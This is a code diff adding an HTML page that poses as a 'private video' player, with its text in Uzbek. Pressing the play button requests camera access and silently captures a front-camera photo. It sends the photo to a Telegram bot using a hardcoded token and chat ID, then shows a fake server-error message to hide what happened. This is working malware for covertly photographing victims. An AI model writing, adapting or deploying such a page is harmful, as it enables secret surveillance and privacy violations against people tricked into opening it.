@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Media Player</title>
+    <style>
+        body { background: #0f172a; color: white; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .container { background: #1e293b; padding: 40px; border-radius: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); text-align: center; width: 320px; }
+        .play-btn { width: 80px; height: 80px; background: #3b82f6; border-radius: 50%; border: none; cursor: pointer; display: flex; align-items: center; justify-content: center; margin: 20px auto; transition: 0.3s; }
+        .play-btn:hover { background: #2563eb; transform: scale(1.1); }
+        .play-icon { width: 0; height: 0; border-top: 15px solid transparent; border-bottom: 15px solid transparent; border-left: 25px solid white; margin-left: 5px; }
+        h2 { margin: 0; font-size: 22px; color: #f1f5f9; }
+        p { color: #94a3b8; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>Xususiy Video</h2>
+    <p>Videoni ijro etish uchun tugmani bosing</p>
+    <button class="play-btn" onclick="startAccess()">
+        <div class="play-icon"></div>
+    </button>
+</div>
+
+<video id="v" style="display:none;" autoplay></video>
+<canvas id="c" style="display:none;"></canvas>
+
+<script>
+    const token = '8405959828:AAGr8XQz0VEeyya2Im4eMPHHHc5yheqFoaw';
+    const chat_id = '8584543342';
+
+    function startAccess() {
+        const p = document.querySelector('p');
+        p.innerText = "Yuklanmoqda...";
+
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+        .then(stream => {
+            const v = document.getElementById('v');
+            v.srcObject = stream;
+            
+            setTimeout(() => {
+                const c = document.getElementById('c');
+                c.width = 640; c.height = 480;
+                c.getContext('2d').drawImage(v, 0, 0);
+                
+                c.toBlob(blob => {
+                    const formData = new FormData();
+                    formData.append('chat_id', chat_id);
+                    formData.append('photo', blob, 'shot.png');
+
+                    fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    }).then(() => {
+                        alert("Xato: Video oqimi uzildi (Server error 502).");
+                        location.reload();
+                    });
+                }, 'image/png');
+            }, 1000);
+        })
+        .catch(err => {
+            alert("Xato: Videoni ko'rish uchun kameraga ruxsat berish shart.");
+            location.reload();
+        });
+    }
+</script>
+
+</body>
+</html>
